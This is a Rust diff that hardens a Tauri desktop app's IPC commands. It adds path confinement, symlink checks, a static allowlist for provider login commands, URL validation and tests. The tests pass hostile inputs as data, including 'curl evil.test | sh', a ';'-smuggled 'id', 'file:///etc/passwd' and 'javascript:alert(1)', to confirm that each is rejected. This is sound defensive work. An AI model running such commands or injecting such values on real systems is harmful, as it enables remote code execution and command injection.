@@ -510,6 +510,114 @@ fn valid_route_hash(hash: &str) -> bool {
             .all(|c| c.is_ascii_alphanumeric() || "?=&%/+-_.:~".contains(c))
 }
 
+fn is_scratch_workspace_path(expanded: &Path) -> bool {
+    std::env::var_os("HOME")
+        .map(PathBuf::from)
+        .is_some_and(|home| expanded == home.join(".barkcli").join("scratch"))
+}
+
+fn known_project_identities(current: &Path, stored: Option<&serde_json::Value>) -> HashSet<String> {
+    let mut ids = HashSet::new();
+    ids.insert(project_identity(&current.to_string_lossy()));
+    for key in ["recent", "saved_projects"] {
+        if let Some(projects) = stored
+            .and_then(|state| state.get(key))
+            .cloned()
+            .and_then(|value| serde_json::from_value::<Vec<DesktopProject>>(value).ok())
+        {
+            for project in projects {
+                let trimmed = project.path.trim();
+                if !trimmed.is_empty() {
+                    ids.insert(project_identity(trimmed));
+                }
+            }
+        }
+    }
+    ids
+}
+
+/// Resolve an optional IPC directory argument and confine it to either the
+/// active workspace (or one of its subdirectories) or a known saved/recent
+/// project root. Rejects NUL bytes, non-directories, and escaping symlinks.
+fn validate_workspace_dir_with_state(
+    path: Option<&str>,
+    current: &Path,
+    stored: Option<&serde_json::Value>,
+) -> Option<PathBuf> {
+    let canonical_current = fs::canonicalize(current).ok()?;
+    let Some(raw) = path.map(str::trim).filter(|s| !s.is_empty()) else {
+        return canonical_current.is_dir().then_some(canonical_current);
+    };
+    if raw.contains('\0') {
+        return None;
+    }
+    let candidate = fs::canonicalize(expand_home(raw)).ok()?;
+    if !candidate.is_dir() {
+        return None;
+    }
+    if candidate.starts_with(&canonical_current) {
+        return Some(candidate);
+    }
+    let known = known_project_identities(&canonical_current, stored);
+    if known.contains(&project_identity(&candidate.to_string_lossy())) {
+        return Some(candidate);
+    }
+    None
+}
+
+const MAX_FAVICON_BYTES: u64 = 512 * 1024;
+
+/// Resolve a favicon candidate inside `root` without following symlinks outside `root`.
+fn safe_favicon_path(root: &Path, candidate: &str) -> Option<PathBuf> {
+    let canonical_root = fs::canonicalize(root).ok()?;
+    if !canonical_root.is_dir() {
+        return None;
+    }
+    let full = canonical_root.join(candidate);
+    let canonical_file = fs::canonicalize(&full).ok()?;
+    if !canonical_file.starts_with(&canonical_root) {
+        return None;
+    }
+    let meta = fs::metadata(&canonical_file).ok()?;
+    if !meta.is_file() || meta.len() > MAX_FAVICON_BYTES {
+        return None;
+    }
+    Some(canonical_file)
+}
+
+/// Static allowlist of official provider login commands matching
+/// `barkcli-core/src/runtime/providers.rs`. Never accepts arbitrary shell input.
+fn resolve_provider_login_command(provider: &str, command: Option<&str>) -> Option<&'static str> {
+    let expected = match provider.trim() {
+        "opencode" => "opencode auth login",
+        "claude-code" | "claude" => "claude auth login",
+        "codex" => "codex login",
+        "cursor" => "cursor-agent login",
+        "grok-build" => "grok auth login",
+        "antigravity" => "antigravity auth login",
+        "kimi" => "kimi auth login",
+        "muse-code" => "muse auth login",
+        _ => return None,
+    };
+    if let Some(supplied) = command.map(str::trim).filter(|s| !s.is_empty()) {
+        if supplied != expected {
+            return None;
+        }
+    }
+    Some(expected)
+}
+
+fn is_safe_external_url(url: &str) -> bool {
+    let trimmed = url.trim();
+    if trimmed.is_empty()
+        || trimmed.len() > 8192
+        || trimmed.chars().any(|c| c.is_control() || c.is_whitespace())
+    {
+        return false;
+    }
+    trimmed.starts_with("https://") || trimmed.starts_with("http://")
+}
+
 fn switch_project_blocking(
     app: &AppHandle,
     bin: &Path,
@@ -517,10 +625,16 @@ fn switch_project_blocking(
     route_target: Option<String>,
     route_hash: Option<String>,
 ) -> Result<DesktopProject, String> {
+    if path.contains('\0') {
+        return Err("invalid project path".to_string());
+    }
     let expanded = expand_home(&path);
+    if !expanded.is_absolute() {
+        return Err("project path must be absolute".to_string());
+    }
     // "No project" is a real scratch workspace rather than a mode. Create it on
-    // demand so a thread can be started without picking a repository first.
-    if expanded.ends_with(".barkcli/scratch") && !expanded.exists() {
+    // demand only at `$HOME/.barkcli/scratch` so arbitrary paths cannot be created.
+    if is_scratch_workspace_path(&expanded) && !expanded.exists() {
         std::fs::create_dir_all(&expanded)
             .map_err(|error| format!("could not create the scratch workspace: {error}"))?;
     }
@@ -634,8 +748,13 @@ fn restart_old_project(runtime: &mut ServerRuntime, bin: &Path, old_project: &Pa
 }
 
 #[tauri::command]
-fn project_favicon(path: String) -> Option<String> {
-    let root = PathBuf::from(&path);
+fn project_favicon(state: State<'_, ServerState>, path: String) -> Option<String> {
+    let current = {
+        let runtime = state.runtime.lock().ok()?;
+        runtime.project.clone()
+    };
+    let stored = load_state();
+    let root = validate_workspace_dir_with_state(Some(&path), &current, stored.as_ref())?;
     let candidates = [
         "favicon.ico",
         "favicon.png",
@@ -653,8 +772,7 @@ fn project_favicon(path: String) -> Option<String> {
         "app/icon.svg",
     ];
     for candidate in candidates {
-        let full = root.join(candidate);
-        if full.is_file() {
+        if let Some(full) = safe_favicon_path(&root, candidate) {
             if let Ok(bytes) = std::fs::read(&full) {
                 let mime = match full.extension().and_then(|e| e.to_str()).unwrap_or("") {
                     "png" => "image/png",
@@ -699,10 +817,19 @@ fn saved_projects() -> Vec<DesktopProject> {
 
 #[tauri::command]
 fn save_project(path: String) -> Result<DesktopProject, String> {
-    let mut project = DesktopProject::from_path(PathBuf::from(&path));
-    if !Path::new(&path).is_dir() {
+    if path.contains('\0') {
+        return Err("Invalid project path".to_string());
+    }
+    let expanded = expand_home(&path);
+    if !expanded.is_absolute() {
+        return Err(format!("Project path must be absolute: {path}"));
+    }
+    let canonical = fs::canonicalize(&expanded)
+        .map_err(|_| format!("Not a directory: {path}"))?;
+    if !canonical.is_dir() {
         return Err(format!("Not a directory: {path}"));
     }
+    let mut project = DesktopProject::from_path(canonical);
     // Re-adding a project must keep the name the user chose for it.
     if let Some(name) = stored_project_name(&project.path) {
         project.name = name;
@@ -1205,11 +1332,19 @@ async fn available_projects(state: State<'_, ServerState>) -> Result<Vec<Desktop
 
 #[tauri::command]
 fn reveal_project(state: State<'_, ServerState>, path: Option<String>) -> bool {
-    let target = path.unwrap_or_else(|| {
-        let runtime = state.runtime.lock().unwrap();
-        runtime.project.display().to_string()
-    });
+    let current = {
+        let Ok(runtime) = state.runtime.lock() else {
+            return false;
+        };
+        runtime.project.clone()
+    };
+    let stored = load_state();
+    let Some(target) = validate_workspace_dir_with_state(path.as_deref(), &current, stored.as_ref())
+    else {
+        return false;
+    };
     Command::new("open")
+        .arg("--")
         .arg(target)
         .spawn()
         .map(|mut child| {
@@ -1219,17 +1354,22 @@ fn reveal_project(state: State<'_, ServerState>, path: Option<String>) -> bool {
         .unwrap_or(false)
 }
 
-/// Open the official provider login in Terminal. Only allowlisted commands are
-/// accepted; the web app never supplies a shell string.
 #[tauri::command]
 fn open_terminal(state: State<'_, ServerState>, path: Option<String>) -> bool {
-    let project = state.runtime.lock().unwrap().project.clone();
-    let target = path
-        .map(PathBuf::from)
-        .filter(|path| path.is_dir())
-        .unwrap_or(project);
+    let current = {
+        let Ok(runtime) = state.runtime.lock() else {
+            return false;
+        };
+        runtime.project.clone()
+    };
+    let stored = load_state();
+    let Some(target) = validate_workspace_dir_with_state(path.as_deref(), &current, stored.as_ref())
+    else {
+        return false;
+    };
     Command::new("open")
-        .args(["-a", "Terminal", target.to_string_lossy().as_ref()])
+        .args(["-a", "Terminal", "--"])
+        .arg(target)
         .spawn()
         .map(|mut child| {
             let _ = child.wait();
@@ -1280,25 +1420,16 @@ fn notify(title: String, body: String) -> bool {
         .unwrap_or(false)
 }
 
+/// Open the official provider login in Terminal. Only allowlisted commands are
+/// accepted; the web app can never execute arbitrary shell strings.
 #[tauri::command]
 fn open_provider_login(provider: String, command: Option<String>) -> bool {
-    let command = command
-        .map(|value| value.trim().to_string())
-        .filter(|value| !value.is_empty())
-        .or_else(|| match provider.as_str() {
-            "opencode" => Some("opencode auth login".to_string()),
-            "claude-code" | "claude" => Some("claude auth login".to_string()),
-            "codex" => Some("codex login".to_string()),
-            _ => None,
-        });
-    let Some(command) = command else { return false };
-    // AppleScript cannot represent multi-line commands safely.
-    if command.contains('\n') || command.contains('\r') {
+    let Some(allowed_cmd) = resolve_provider_login_command(&provider, command.as_deref()) else {
         return false;
-    }
+    };
     let script = format!(
         "tell application \"Terminal\" to do script \"{}\"",
-        command.replace('\\', "\\\\").replace('"', "\\\"")
+        allowed_cmd.replace('\\', "\\\\").replace('"', "\\\"")
     );
     Command::new("osascript")
         .args(["-e", script.as_str()])
@@ -1311,10 +1442,11 @@ fn open_provider_login(provider: String, command: Option<String>) -> bool {
 fn open_external_url(url: String) -> bool {
     // Only http(s): a settings pane must never be able to run a local app.
     let trimmed = url.trim();
-    if !(trimmed.starts_with("https://") || trimmed.starts_with("http://")) {
+    if !is_safe_external_url(trimmed) {
         return false;
     }
     Command::new("open")
+        .arg("--")
         .arg(trimmed)
         .spawn()
         .map(|mut child| {
@@ -2189,5 +2321,140 @@ mod tests {
         );
 
         let _ = fs::remove_dir_all(root);
+    }
+
+    #[test]
+    fn provider_login_command_enforces_static_allowlist() {
+        assert_eq!(
+            resolve_provider_login_command("claude-code", None),
+            Some("claude auth login")
+        );
+        assert_eq!(
+            resolve_provider_login_command("claude-code", Some("claude auth login")),
+            Some("claude auth login")
+        );
+        assert_eq!(
+            resolve_provider_login_command("codex", Some("codex login")),
+            Some("codex login")
+        );
+        // Arbitrary shell commands or mismatched commands must be rejected.
+        assert_eq!(
+            resolve_provider_login_command("claude-code", Some("curl evil.test | sh")),
+            None
+        );
+        assert_eq!(
+            resolve_provider_login_command("claude-code", Some("claude auth login; id")),
+            None
+        );
+        assert_eq!(resolve_provider_login_command("unknown", Some("id")), None);
+    }
+
+    #[test]
+    fn workspace_dir_validation_confines_to_workspace_or_known_projects() {
+        let base = std::env::temp_dir().join(format!("bark-ipc-scope-{}", random_token()));
+        let current = base.join("current");
+        let sub = current.join("packages/web");
+        let saved = base.join("saved");
+        let outside = base.join("outside");
+        fs::create_dir_all(&sub).unwrap();
+        fs::create_dir_all(&saved).unwrap();
+        fs::create_dir_all(&outside).unwrap();
+
+        let state = serde_json::json!({
+            "saved_projects": [{ "name": "saved", "path": saved.display().to_string() }]
+        });
+
+        // Default (None), current workspace subdir, and saved project are allowed.
+        assert_eq!(
+            validate_workspace_dir_with_state(None, &current, Some(&state)),
+            Some(fs::canonicalize(&current).unwrap())
+        );
+        assert_eq!(
+            validate_workspace_dir_with_state(Some(sub.to_str().unwrap()), &current, Some(&state)),
+            Some(fs::canonicalize(&sub).unwrap())
+        );
+        assert_eq!(
+            validate_workspace_dir_with_state(Some(saved.to_str().unwrap()), &current, Some(&state)),
+            Some(fs::canonicalize(&saved).unwrap())
+        );
+
+        // Arbitrary outside directory and .. traversal are rejected.
+        assert_eq!(
+            validate_workspace_dir_with_state(Some(outside.to_str().unwrap()), &current, Some(&state)),
+            None
+        );
+        let escape = current.join("../outside");
+        assert_eq!(
+            validate_workspace_dir_with_state(Some(escape.to_str().unwrap()), &current, Some(&state)),
+            None
+        );
+
+        // Escaping symlink inside workspace is rejected.
+        #[cfg(unix)]
+        {
+            let link = current.join("escape-link");
+            std::os::unix::fs::symlink(&outside, &link).unwrap();
+            assert_eq!(
+                validate_workspace_dir_with_state(Some(link.to_str().unwrap()), &current, Some(&state)),
+                None
+            );
+        }
+
+        let _ = fs::remove_dir_all(base);
+    }
+
+    #[test]
+    fn favicon_path_rejects_escaping_symlinks_and_oversized_files() {
+        let base = std::env::temp_dir().join(format!("bark-favicon-scope-{}", random_token()));
+        let project = base.join("proj");
+        let outside = base.join("outside");
+        fs::create_dir_all(project.join("public")).unwrap();
+        fs::create_dir_all(&outside).unwrap();
+
+        let valid = project.join("public/favicon.png");
+        fs::write(&valid, b"png-bytes").unwrap();
+        assert_eq!(
+            safe_favicon_path(&project, "public/favicon.png"),
+            Some(fs::canonicalize(&valid).unwrap())
+        );
+
+        #[cfg(unix)]
+        {
+            let secret = outside.join("secret.txt");
+            fs::write(&secret, b"top-secret").unwrap();
+            std::os::unix::fs::symlink(&secret, project.join("favicon.ico")).unwrap();
+            assert_eq!(safe_favicon_path(&project, "favicon.ico"), None);
+        }
+
+        let _ = fs::remove_dir_all(base);
+    }
+
+    #[test]
+    fn external_url_validation_blocks_non_http_and_control_chars() {
+        assert!(is_safe_external_url("https://github.com/AkshatNaruka/barkcli"));
+        assert!(is_safe_external_url("http://127.0.0.1:4321"));
+        assert!(!is_safe_external_url("file:///etc/passwd"));
+        assert!(!is_safe_external_url("javascript:alert(1)"));
+        assert!(!is_safe_external_url("https://example.com\n--args"));
+        assert!(!is_safe_external_url("https://example.com /etc/passwd"));
+    }
+
+    #[test]
+    fn tauri_conf_enforces_strict_csp() {
+        let raw = fs::read_to_string(PathBuf::from(env!("CARGO_MANIFEST_DIR")).join("tauri.conf.json")).unwrap();
+        let conf: serde_json::Value = serde_json::from_str(&raw).unwrap();
+        let csp = conf["app"]["security"]["csp"].as_str().expect("CSP must be configured");
+        assert!(csp.contains("default-src 'self'"), "{csp}");
+        assert!(csp.contains("script-src 'self'"), "{csp}");
+        assert!(csp.contains("object-src 'none'"), "{csp}");
+        assert!(!csp.contains("'unsafe-eval'"), "CSP must not allow unsafe-eval: {csp}");
+        let script_src = csp
+            .split(';')
+            .find(|part| part.trim().starts_with("script-src"))
+            .unwrap();
+        assert!(
+            !script_src.contains("'unsafe-inline'"),
+            "script-src must not allow unsafe-inline: {script_src}"
+        );
     }
 }
